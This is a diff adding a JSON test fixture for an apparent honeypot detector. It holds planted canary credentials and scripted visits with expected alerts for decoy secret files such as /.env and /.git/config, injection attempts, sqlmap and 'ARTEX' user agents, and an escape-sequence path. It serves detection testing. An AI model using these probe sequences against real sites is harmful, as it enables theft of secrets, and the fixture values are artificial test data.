+			"token": "g7dbf0lDoVpiLpaWl4j2uXNT"
+		},
+		{
+			"secret": "060079af669c24cb606f936d1498b549fbee0ab8d032d46279fcfa9ae9840c7e",
+			"address": "2a02:a31a::",
+			"kind": "admin_password",
+			"token": "uF8A93zrElElffaTdaurvm"
+		},
+		{
+			"secret": "060079af669c24cb606f936d1498b549fbee0ab8d032d46279fcfa9ae9840c7e",
+			"address": "2a02:a31a::",
+			"kind": "api_key",
+			"token": "afl9enU1YaimpbKyPSalkUkm08wfmFCWlqGUy7mR3CNKd9MY"
+		},
+		{
+			"secret": "060079af669c24cb606f936d1498b549fbee0ab8d032d46279fcfa9ae9840c7e",
+			"address": "2a02:a31a::",
+			"kind": "db_password",
+			"token": "A1pwrAP9EQ3CU1JhxpHyOKNMg5"
+		},
+		{
+			"secret": "90dc76e88c8d791e9fa3f87c0c1f58ddc2210326931c95cb9a98c872e45a8932",
+			"address": "203.0.113.9",
+			"kind": "admin_password",
+			"token": "J7aOIot1L6J4D9k5lSnVsIpSwRqjWjgZ"
+		},
+		{
+			"secret": "90dc76e88c8d791e9fa3f87c0c1f58ddc2210326931c95cb9a98c872e45a8932",
+			"address": "203.0.113.9",
+			"kind": "api_key",
+			"token": "GCUe6dQ7YrclyuFQ2aXTDp6O7vx35Q6IYTLdelMUM91"
+		},
+		{
+			"secret": "90dc76e88c8d791e9fa3f87c0c1f58ddc2210326931c95cb9a98c872e45a8932",
+			"address": "203.0.113.9",
+			"kind": "db_password",
+			"token": "ySPPQdriEUo3hq6ekXVX02lj"
+		},
+		{
+			"secret": "b71a9d8de8cc1febe9f8dbb192bb59583491536bc4be2578a253aa86b0301aee",
+			"address": "198.51.100.255",
+			"kind": "admin_password",
+			"token": "jg29tHt7IF6Fg1fWpEEWNk"
+		},
+		{
+			"secret": "b71a9d8de8cc1febe9f8dbb192bb59583491536bc4be2578a253aa86b0301aee",
+			"address": "198.51.100.255",
+			"kind": "api_key",
+			"token": "api_p3dzbu9ie44XLvWlLWBCWpnmdX93a7C9YAQWkestoqM"
+		},
+		{
+			"secret": "b71a9d8de8cc1febe9f8dbb192bb59583491536bc4be2578a253aa86b0301aee",
+			"address": "198.51.100.255",
+			"kind": "db_password",
+			"token": "ibK2fXxwVhugNljC0gYztD15"
+		},
+		{
+			"secret": "743c0bdce415cf33bb33d38cb1e9d940fa1310cf94169d38502aa2c826160b5d",
+			"address": "0.0.0.1",
+			"kind": "admin_password",
+			"token": "e66bb420e1b5e5d8f4a87c4dbcea5e76"
+		},
+		{
+			"secret": "743c0bdce415cf33bb33d38cb1e9d940fa1310cf94169d38502aa2c826160b5d",
+			"address": "0.0.0.1",
+			"kind": "api_key",
+			"token": "n3vx9punsqtxppo0z1d30is25vqr26a2oxcv"
+		},
+		{
+			"secret": "743c0bdce415cf33bb33d38cb1e9d940fa1310cf94169d38502aa2c826160b5d",
+			"address": "0.0.0.1",
+			"kind": "db_password",
+			"token": "5ttHl9guXYMGiiYKd2OfDyP5"
+		},
+		{
+			"secret": "cdd0bddf1904e8c7acfa571b33011dab168b5c3e06f649c38375ab348e04a121",
+			"address": "2001:db8::",
+			"kind": "admin_password",
+			"token": "5ecd8931c138232953a8d0c568497f86"
+		},
+		{
+			"secret": "cdd0bddf1904e8c7acfa571b33011dab168b5c3e06f649c38375ab348e04a121",
+			"address": "2001:db8::",
+			"kind": "api_key",
+			"token": "mela1m3phqt7lwz5grsjzqakbiq9qlaf3bbf"
+		},
+		{
+			"secret": "cdd0bddf1904e8c7acfa571b33011dab168b5c3e06f649c38375ab348e04a121",
+			"address": "2001:db8::",
+			"kind": "db_password",
+			"token": "ii5qoHkLdfgyG20q2mMHS32NxaFHnf"
+		},
+		{
+			"secret": "0f13b6d22845923d22d19c4f9c256ee8c61da919aa3d1b72d78911156bfa8e21",
+			"address": "2001:db8:1:2::",
+			"kind": "admin_password",
+			"token": "7HlFGkGbT2uyDjOIT5G6XU"
+		},
+		{
+			"secret": "0f13b6d22845923d22d19c4f9c256ee8c61da919aa3d1b72d78911156bfa8e21",
+			"address": "2001:db8:1:2::",
+			"kind": "api_key",
+			"token": "dab44f4e34f16ccbc92db607d52162ea"
+		},
+		{
+			"secret": "0f13b6d22845923d22d19c4f9c256ee8c61da919aa3d1b72d78911156bfa8e21",
+			"address": "2001:db8:1:2::",
+			"kind": "db_password",
+			"token": "7byf1n1a6lytos438w4ppnber"
+		},
+		{
+			"secret": "1e598f2dc1930e932e2d1761ab84204a5641dc893ba846bf356362405881e945",
+			"address": "2a02:a31a::",
+			"kind": "admin_password",
+			"token": "77tSVkrOl6xMeeARCxxKIG"
+		},
+		{
+			"secret": "1e598f2dc1930e932e2d1761ab84204a5641dc893ba846bf356362405881e945",
+			"address": "2a02:a31a::",
+			"kind": "api_key",
+			"token": "7d2fcb42911d64c9629a6e0fe4fca98a3f3d67a1"
+		},
+		{
+			"secret": "1e598f2dc1930e932e2d1761ab84204a5641dc893ba846bf356362405881e945",
+			"address": "2a02:a31a::",
+			"kind": "db_password",
+			"token": "9dh0kqg8x19d5mvs1aprtbihhhda"
+		}
+	],
+	"visits": {
+		"decoys": [
+			{
+				"after": 0,
+				"do": "decoy",
+				"path": "/.env",
+				"method": "GET",
+				"kind": "/.env",
+				"events": [
+					{
+						"time": "2026-12-01T09:00:00Z",
+						"client": "203.0.113.9",
+						"level": "low",
+						"score": 40,
+						"signal": "decoy_touched",
+						"detail": "opened the decoy /.env",
+						"signals": [
+							"decoy_touched"
+						],
+						"method": "GET",
+						"path": "/.env"
+					}
+				],
+				"evidence": ""
+			},
+			{
+				"after": 1,
+				"do": "decoy",
+				"path": "/.git/config",
+				"method": "GET",
+				"kind": "/.git/config",
+				"events": [
+					{
+						"time": "2026-12-01T09:00:01Z",
+						"client": "203.0.113.9",
+						"level": "low",
+						"score": 45,
+						"signal": "decoy_touched",
+						"detail": "opened the decoy /.git/config",
+						"signals": [
+							"decoy_touched"
+						],
+						"method": "GET",
+						"path": "/.git/config"
+					}
+				],
+				"evidence": ""
+			},
+			{
+				"after": 1,
+				"do": "decoy",
+				"path": "/backup.sql",
+				"method": "GET",
+				"kind": "/backup.sql",
+				"events": [
+					{
+						"time": "2026-12-01T09:00:02Z",
+						"client": "203.0.113.9",
+						"level": "medium",
+						"score": 50,
+						"signal": "decoy_touched",
+						"detail": "opened the decoy /backup.sql",
+						"signals": [
+							"decoy_touched"
+						],
+						"method": "GET",
+						"path": "/backup.sql"
+					}
+				],
+				"evidence": ""
+			},
+			{
+				"after": 1,
+				"do": "decoy",
+				"path": "/.env.backup",
+				"method": "GET",
+				"kind": "/.env.backup",
+				"events": [
+					{
+						"time": "2026-12-01T09:00:03Z",
+						"client": "203.0.113.9",
+						"level": "medium",
+						"score": 55,
+						"signal": "decoy_touched",
+						"detail": "opened the decoy /.env.backup",
+						"signals": [
+							"decoy_touched"
+						],
+						"method": "GET",
+						"path": "/.env.backup"
+					}
+				],
+				"evidence": ""
+			},
+			{
+				"after": 1,
+				"do": "decoy",
+				"path": "/.git/HEAD",
+				"method": "GET",
+				"kind": "/.git/HEAD",
+				"events": [],
+				"evidence": ""
+			}
+		],
+		"forged link": [
+			{
+				"after": 0,
+				"do": "canary",
+				"path": "/",
+				"method": "GET",
+				"kind": "api_key",
+				"origin": "198.51.100.7",
+				"events": [
+					{
+						"time": "2026-12-01T09:00:00Z",
+						"client": "203.0.113.9",
+						"level": "high",
+						"score": 100,
+						"signal": "planted_credential_unconfirmed",
+						"detail": "used a planted api_key that was given to 198.51.100.7",
+						"signals": [
+							"planted_credential_unconfirmed"
+						],
+						"linked_to": "198.51.100.7",
+						"method": "GET",
+						"path": "/"
+					}
+				],
+				"evidence": ""
+			},
+			{
+				"after": 9,
+				"do": "content",
+				"path": "/x",
+				"method": "GET",
+				"program": true,
+				"own": true,
+				"kinds": [
+					"SQL injection"
+				],
+				"request": "/x?1",
+				"events": [
+					{
+						"time": "2026-12-01T09:00:09Z",
+						"client": "203.0.113.9",
+						"level": "high",
+						"score": 100,
+						"signal": "attack_pattern",
+						"detail": "tried an attack: SQL injection",
+						"signals": [
+							"attack_pattern",
+							"planted_credential_unconfirmed"
+						],
+						"method": "GET",
+						"path": "/x"
+					}
+				],
+				"evidence": ""
+			}
+		],
+		"hostile page": [
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"kinds": [
+					"SQL injection"
+				],
+				"request": "/search?0",
+				"events": [
+					{
+						"time": "2026-12-01T09:00:03Z",
+						"client": "203.0.113.9",
+						"level": "low",
+						"score": 20,
+						"signal": "attack_pattern",
+						"detail": "tried an attack: SQL injection",
+						"signals": [
+							"attack_pattern"
+						],
+						"method": "GET",
+						"path": "/search"
+					}
+				],
+				"evidence": ""
+			},
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"kinds": [
+					"SQL injection"
+				],
+				"request": "/search?1",
+				"events": [],
+				"evidence": ""
+			},
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"kinds": [
+					"SQL injection"
+				],
+				"request": "/search?2",
+				"events": [],
+				"evidence": ""
+			},
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"kinds": [
+					"SQL injection"
+				],
+				"request": "/search?3",
+				"events": [],
+				"evidence": ""
+			},
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"kinds": [
+					"SQL injection"
+				],
+				"request": "/search?4",
+				"events": [],
+				"evidence": ""
+			},
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"kinds": [
+					"SQL injection"
+				],
+				"request": "/search?5",
+				"events": [],
+				"evidence": ""
+			},
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"kinds": [
+					"SQL injection"
+				],
+				"request": "/search?6",
+				"events": [],
+				"evidence": ""
+			}
+		],
+		"many kinds": [
+			{
+				"after": 0,
+				"do": "content",
+				"path": "/a",
+				"method": "GET",
+				"kinds": [
+					"SQL injection",
+					"running commands",
+					"template injection",
+					"script injection"
+				],
+				"request": "/a?1",
+				"events": [
+					{
+						"time": "2026-12-01T09:00:00Z",
+						"client": "203.0.113.9",
+						"level": "low",
+						"score": 20,
+						"signal": "attack_pattern",
+						"detail": "tried an attack: SQL injection",
+						"signals": [
+							"attack_pattern"
+						],
+						"method": "GET",
+						"path": "/a"
+					},
+					{
+						"time": "2026-12-01T09:00:00Z",
+						"client": "203.0.113.9",
+						"level": "low",
+						"score": 35,
+						"signal": "attack_pattern",
+						"detail": "tried an attack: running commands",
+						"signals": [
+							"attack_pattern"
+						],
+						"method": "GET",
+						"path": "/a"
+					},
+					{
+						"time": "2026-12-01T09:00:00Z",
+						"client": "203.0.113.9",
+						"level": "medium",
+						"score": 50,
+						"signal": "attack_pattern",
+						"detail": "tried an attack: template injection",
+						"signals": [
+							"attack_pattern"
+						],
+						"method": "GET",
+						"path": "/a"
+					}
+				],
+				"evidence": ""
+			}
+		],
+		"mark of a tool": [
+			{
+				"after": 0,
+				"do": "content",
+				"path": "/a",
+				"method": "GET",
+				"request": "/a",
+				"mark": "artex-probe-",
+				"tool": "ARTEX",
+				"events": [
+					{
+						"time": "2026-12-01T09:00:00Z",
+						"client": "203.0.113.9",
+						"level": "low",
+						"score": 40,
+						"signal": "attack_tool_probe",
+						"detail": "sent the mark of the attack tool ARTEX: artex-probe-",
+						"signals": [
+							"attack_tool_probe"
+						],
+						"method": "GET",
+						"path": "/a",
+						"tool": "ARTEX"
+					}
+				],
+				"evidence": ""
+			}
+		],
+		"named agent": [
+			{
+				"after": 0,
+				"do": "seen",
+				"ua": "artex/1.0",
+				"path": "/",
+				"method": "GET",
+				"events": [
+					{
+						"time": "2026-12-01T09:00:00Z",
+						"client": "203.0.113.9",
+						"level": "medium",
+						"score": 50,
+						"signal": "ai_attack_tool_user_agent",
+						"detail": "user agent of the AI attack tool ARTEX",
+						"signals": [
+							"ai_attack_tool_user_agent"
+						],
+						"method": "GET",
+						"path": "/",
+						"user_agent": "artex/1.0",
+						"tool": "ARTEX"
+					}
+				],
+				"evidence": ""
+			},
+			{
+				"after": 5,
+				"do": "seen",
+				"ua": "artex/1.0",
+				"path": "/b",
+				"method": "GET",
+				"events": [],
+				"evidence": ""
+			},
+			{
+				"after": 5,
+				"do": "decoy",
+				"ua": "artex/1.0",
+				"path": "/.env",
+				"method": "GET",
+				"kind": "/.env",
+				"events": [
+					{
+						"time": "2026-12-01T09:00:10Z",
+						"client": "203.0.113.9",
+						"level": "high",
+						"score": 90,
+						"signal": "decoy_touched",
+						"detail": "opened the decoy /.env",
+						"signals": [
+							"ai_attack_tool_user_agent",
+							"decoy_touched"
+						],
+						"method": "GET",
+						"path": "/.env",
+						"user_agent": "artex/1.0",
+						"tool": "ARTEX"
+					}
+				],
+				"evidence": ""
+			},
+			{
+				"after": 1,
+				"do": "seen",
+				"ua": "artex/1.0",
+				"path": "/c",
+				"method": "GET",
+				"events": [],
+				"evidence": "ai_attack_tool_user_agent"
+			}
+		],
+		"own token": [
+			{
+				"after": 0,
+				"do": "canary",
+				"path": "/",
+				"method": "GET",
+				"kind": "api_key",
+				"origin": "203.0.113.9",
+				"proof": true,
+				"events": [
+					{
+						"time": "2026-12-01T09:00:00Z",
+						"client": "203.0.113.9",
+						"level": "high",
+						"score": 100,
+						"signal": "planted_credential_used",
+						"detail": "used a planted api_key",
+						"signals": [
+							"planted_credential_used"
+						],
+						"method": "GET",
+						"path": "/"
+					}
+				],
+				"evidence": "planted_credential_used"
+			}
+		],
+		"person with SQL": [
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"own": true,
+				"kinds": [
+					"SQL injection"
+				],
+				"request": "/search?0",
+				"events": [
+					{
+						"time": "2026-12-01T09:00:03Z",
+						"client": "203.0.113.9",
+						"level": "low",
+						"score": 20,
+						"signal": "attack_pattern",
+						"detail": "tried an attack: SQL injection",
+						"signals": [
+							"attack_pattern"
+						],
+						"method": "GET",
+						"path": "/search"
+					}
+				],
+				"evidence": ""
+			},
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"own": true,
+				"kinds": [
+					"SQL injection"
+				],
+				"request": "/search?1",
+				"events": [],
+				"evidence": ""
+			},
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"own": true,
+				"kinds": [
+					"SQL injection"
+				],
+				"request": "/search?2",
+				"events": [],
+				"evidence": ""
+			},
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"own": true,
+				"kinds": [
+					"SQL injection"
+				],
+				"request": "/search?3",
+				"events": [],
+				"evidence": ""
+			},
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"own": true,
+				"kinds": [
+					"SQL injection"
+				],
+				"request": "/search?4",
+				"events": [
+					{
+						"time": "2026-12-01T09:00:15Z",
+						"client": "203.0.113.9",
+						"level": "high",
+						"score": 80,
+						"signal": "attack_series",
+						"detail": "5 or more different attack requests in an hour, and no link or page could have caused them",
+						"signals": [
+							"attack_pattern",
+							"attack_series"
+						],
+						"method": "GET",
+						"path": "/search"
+					}
+				],
+				"evidence": "attack_series"
+			},
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"own": true,
+				"kinds": [
+					"SQL injection"
+				],
+				"request": "/search?5",
+				"events": [],
+				"evidence": "attack_series"
+			},
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"own": true,
+				"kinds": [
+					"SQL injection"
+				],
+				"request": "/search?6",
+				"events": [],
+				"evidence": "attack_series"
+			}
+		],
+		"program at decoys": [
+			{
+				"after": 2,
+				"do": "decoy",
+				"path": "/0/.env",
+				"method": "GET",
+				"program": true,
+				"own": true,
+				"kind": "/.env",
+				"events": [
+					{
+						"time": "2026-12-01T09:00:02Z",
+						"client": "203.0.113.9",
+						"level": "low",
+						"score": 40,
+						"signal": "decoy_touched",
+						"detail": "opened the decoy /.env",
+						"signals": [
+							"decoy_touched"
+						],
+						"method": "GET",
+						"path": "/0/.env"
+					}
+				],
+				"evidence": ""
+			},
+			{
+				"after": 2,
+				"do": "decoy",
+				"path": "/1/.env",
+				"method": "GET",
+				"program": true,
+				"own": true,
+				"kind": "/.env",
+				"events": [],
+				"evidence": ""
+			},
+			{
+				"after": 2,
+				"do": "decoy",
+				"path": "/2/.env",
+				"method": "GET",
+				"program": true,
+				"own": true,
+				"kind": "/.env",
+				"events": [],
+				"evidence": ""
+			},
+			{
+				"after": 2,
+				"do": "decoy",
+				"path": "/3/.env",
+				"method": "GET",
+				"program": true,
+				"own": true,
+				"kind": "/.env",
+				"events": [],
+				"evidence": ""
+			},
+			{
+				"after": 2,
+				"do": "decoy",
+				"path": "/4/.env",
+				"method": "GET",
+				"program": true,
+				"own": true,
+				"kind": "/.env",
+				"events": [
+					{
+						"time": "2026-12-01T09:00:10Z",
+						"client": "203.0.113.9",
+						"level": "high",
+						"score": 100,
+						"signal": "attack_series",
+						"detail": "5 or more different attack requests in an hour, and no link or page could have caused them",
+						"signals": [
+							"attack_series",
+							"decoy_touched"
+						],
+						"method": "GET",
+						"path": "/4/.env"
+					}
+				],
+				"evidence": "attack_series"
+			},
+			{
+				"after": 2,
+				"do": "decoy",
+				"path": "/5/.env",
+				"method": "GET",
+				"program": true,
+				"own": true,
+				"kind": "/.env",
+				"events": [],
+				"evidence": "attack_series"
+			}
+		],
+		"scanner": [
+			{
+				"after": 0,
+				"do": "seen",
+				"ua": "sqlmap/1",
+				"path": "/",
+				"method": "GET",
+				"events": [
+					{
+						"time": "2026-12-01T09:00:00Z",
+						"client": "203.0.113.9",
+						"level": "low",
+						"score": 20,
+						"signal": "scanner_user_agent",
+						"detail": "user agent of the scanner sqlmap",
+						"signals": [
+							"scanner_user_agent"
+						],
+						"method": "GET",
+						"path": "/",
+						"user_agent": "sqlmap/1"
+					}
+				],
+				"evidence": ""
+			},
+			{
+				"after": 1,
+				"do": "content",
+				"ua": "sqlmap/1",
+				"path": "/x",
+				"method": "GET",
+				"program": true,
+				"own": true,
+				"kinds": [
+					"SQL injection"
+				],
+				"request": "/x?1",
+				"events": [
+					{
+						"time": "2026-12-01T09:00:01Z",
+						"client": "203.0.113.9",
+						"level": "low",
+						"score": 40,
+						"signal": "attack_pattern",
+						"detail": "tried an attack: SQL injection",
+						"signals": [
+							"attack_pattern",
+							"scanner_user_agent"
+						],
+						"method": "GET",
+						"path": "/x",
+						"user_agent": "sqlmap/1"
+					}
+				],
+				"evidence": ""
+			}
+		],
+		"signals end": [
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"program": true,
+				"own": true,
+				"kinds": [
+					"SQL injection"
+				],
+				"request": "/search?0",
+				"events": [
+					{
+						"time": "2026-12-01T09:00:03Z",
+						"client": "203.0.113.9",
+						"level": "low",
+						"score": 20,
+						"signal": "attack_pattern",
+						"detail": "tried an attack: SQL injection",
+						"signals": [
+							"attack_pattern"
+						],
+						"method": "GET",
+						"path": "/search"
+					}
+				],
+				"evidence": ""
+			},
+			{
+				"after": 3601,
+				"do": "decoy",
+				"path": "/.env",
+				"method": "GET",
+				"kind": "/.env",
+				"events": [
+					{
+						"time": "2026-12-01T10:00:04Z",
+						"client": "203.0.113.9",
+						"level": "low",
+						"score": 40,
+						"signal": "decoy_touched",
+						"detail": "opened the decoy /.env",
+						"signals": [
+							"decoy_touched"
+						],
+						"method": "GET",
+						"path": "/.env"
+					}
+				],
+				"evidence": ""
+			},
+			{
+				"after": 1800,
+				"do": "decoy",
+				"path": "/a.env",
+				"method": "GET",
+				"kind": "/a.env",
+				"events": [
+					{
+						"time": "2026-12-01T10:30:04Z",
+						"client": "203.0.113.9",
+						"level": "low",
+						"score": 45,
+						"signal": "decoy_touched",
+						"detail": "opened the decoy /a.env",
+						"signals": [
+							"decoy_touched"
+						],
+						"method": "GET",
+						"path": "/a.env"
+					}
+				],
+				"evidence": ""
+			},
+			{
+				"after": 1801,
+				"do": "decoy",
+				"path": "/.env",
+				"method": "GET",
+				"kind": "/.env",
+				"events": [],
+				"evidence": ""
+			},
+			{
+				"after": 3700,
+				"do": "decoy",
+				"path": "/.env",
+				"method": "GET",
+				"kind": "/.env",
+				"events": [
+					{
+						"time": "2026-12-01T12:01:45Z",
+						"client": "203.0.113.9",
+						"level": "low",
+						"score": 40,
+						"signal": "decoy_touched",
+						"detail": "opened the decoy /.env",
+						"signals": [
+							"decoy_touched"
+						],
+						"method": "GET",
+						"path": "/.env"
+					}
+				],
+				"evidence": ""
+			}
+		],
+		"strange text": [
+			{
+				"after": 0,
+				"do": "decoy",
+				"ua": "żżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżż",
+				"path": "/a\u001b[31m‮/.env",
+				"method": "GET",
+				"kind": "/.env",
+				"events": [
+					{
+						"time": "2026-12-01T09:00:00Z",
+						"client": "203.0.113.9",
+						"level": "low",
+						"score": 40,
+						"signal": "decoy_touched",
+						"detail": "opened the decoy /.env",
+						"signals": [
+							"decoy_touched"
+						],
+						"method": "GET",
+						"path": "/a?[31m?/.env",
+						"user_agent": "żżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżżż..."
+					}
+				],
+				"evidence": ""
+			}
+		],
+		"text in a message": [
+			{
+				"after": 0,
+				"do": "content",
+				"path": "/contact",
+				"method": "GET",
+				"program": true,
+				"own": true,
+				"kinds": [
+					"SQL injection",
+					"running commands"
+				],
+				"events": [
+					{
+						"time": "2026-12-01T09:00:00Z",
+						"client": "203.0.113.9",
+						"level": "low",
+						"score": 20,
+						"signal": "attack_pattern",
+						"detail": "tried an attack: SQL injection",
+						"signals": [
+							"attack_pattern"
+						],
+						"method": "GET",
+						"path": "/contact"
+					},
+					{
+						"time": "2026-12-01T09:00:00Z",
+						"client": "203.0.113.9",
+						"level": "low",
+						"score": 20,
+						"signal": "attack_pattern",
+						"detail": "tried an attack: running commands",
+						"signals": [
+							"attack_pattern"
+						],
+						"method": "GET",
+						"path": "/contact"
+					}
+				],
+				"evidence": ""
+			}
+		],
+		"thief": [
+			{
+				"after": 0,
+				"do": "canary",
+				"path": "/login",
+				"method": "GET",
+				"kind": "admin_password",
+				"origin": "198.51.100.7",
+				"proof": true,
+				"events": [
+					{
+						"time": "2026-12-01T09:00:00Z",
+						"client": "203.0.113.9",
+						"level": "high",
+						"score": 100,
+						"signal": "planted_credential_used",
+						"detail": "used a planted admin_password that was given to 198.51.100.7",
+						"signals": [
+							"planted_credential_used"
+						],
+						"linked_to": "198.51.100.7",
+						"method": "GET",
+						"path": "/login"
+					}
+				],
+				"evidence": "planted_credential_used"
+			},
+			{
+				"after": 9,
+				"do": "canary",
+				"path": "/login",
+				"method": "GET",
+				"kind": "admin_password",
+				"origin": "198.51.100.7",
+				"proof": true,
+				"events": [],
+				"evidence": "planted_credential_used"
+			}
+		],
+		"tool with SQL injection": [
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"program": true,
+				"own": true,
+				"kinds": [
+					"SQL injection"
+				],
+				"request": "/search?0",
+				"events": [
+					{
+						"time": "2026-12-01T09:00:03Z",
+						"client": "203.0.113.9",
+						"level": "low",
+						"score": 20,
+						"signal": "attack_pattern",
+						"detail": "tried an attack: SQL injection",
+						"signals": [
+							"attack_pattern"
+						],
+						"method": "GET",
+						"path": "/search"
+					}
+				],
+				"evidence": ""
+			},
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"program": true,
+				"own": true,
+				"kinds": [
+					"SQL injection"
+				],
+				"request": "/search?1",
+				"events": [
+					{
+						"time": "2026-12-01T09:00:06Z",
+						"client": "203.0.113.9",
+						"level": "high",
+						"score": 100,
+						"signal": "injection_attempt",
+						"detail": "2 or more different attacks on the server in an hour, and only a program sends them like this",
+						"signals": [
+							"attack_pattern",
+							"injection_attempt"
+						],
+						"method": "GET",
+						"path": "/search"
+					}
+				],
+				"evidence": "injection_attempt"
+			},
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"program": true,
+				"own": true,
+				"kinds": [
+					"SQL injection"
+				],
+				"request": "/search?2",
+				"events": [],
+				"evidence": "injection_attempt"
+			},
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"program": true,
+				"own": true,
+				"kinds": [
+					"SQL injection"
+				],
+				"request": "/search?3",
+				"events": [],
+				"evidence": "injection_attempt"
+			}
+		],
+		"tool with scripts": [
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"program": true,
+				"own": true,
+				"kinds": [
+					"script injection"
+				],
+				"request": "/search?0",
+				"events": [
+					{
+						"time": "2026-12-01T09:00:03Z",
+						"client": "203.0.113.9",
+						"level": "low",
+						"score": 20,
+						"signal": "attack_pattern",
+						"detail": "tried an attack: script injection",
+						"signals": [
+							"attack_pattern"
+						],
+						"method": "GET",
+						"path": "/search"
+					}
+				],
+				"evidence": ""
+			},
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"program": true,
+				"own": true,
+				"kinds": [
+					"script injection"
+				],
+				"request": "/search?1",
+				"events": [],
+				"evidence": ""
+			},
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"program": true,
+				"own": true,
+				"kinds": [
+					"script injection"
+				],
+				"request": "/search?2",
+				"events": [],
+				"evidence": ""
+			},
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"program": true,
+				"own": true,
+				"kinds": [
+					"script injection"
+				],
+				"request": "/search?3",
+				"events": [],
+				"evidence": ""
+			},
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"program": true,
+				"own": true,
+				"kinds": [
+					"script injection"
+				],
+				"request": "/search?4",
+				"events": [
+					{
+						"time": "2026-12-01T09:00:15Z",
+						"client": "203.0.113.9",
+						"level": "high",
+						"score": 80,
+						"signal": "attack_series",
+						"detail": "5 or more different attack requests in an hour, and no link or page could have caused them",
+						"signals": [
+							"attack_pattern",
+							"attack_series"
+						],
+						"method": "GET",
+						"path": "/search"
+					}
+				],
+				"evidence": "attack_series"
+			},
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"program": true,
+				"own": true,
+				"kinds": [
+					"script injection"
+				],
+				"request": "/search?5",
+				"events": [],
+				"evidence": "attack_series"
+			},
+			{
+				"after": 3,
+				"do": "content",
+				"path": "/search",
+				"method": "GET",
+				"program": true,
+				"own": true,
+				"kinds": [
+					"script injection"
+				],
+				"request": "/search?6",
+				"events": [],
+				"evidence": "attack_series"
+			}
+		]
+	}
+}
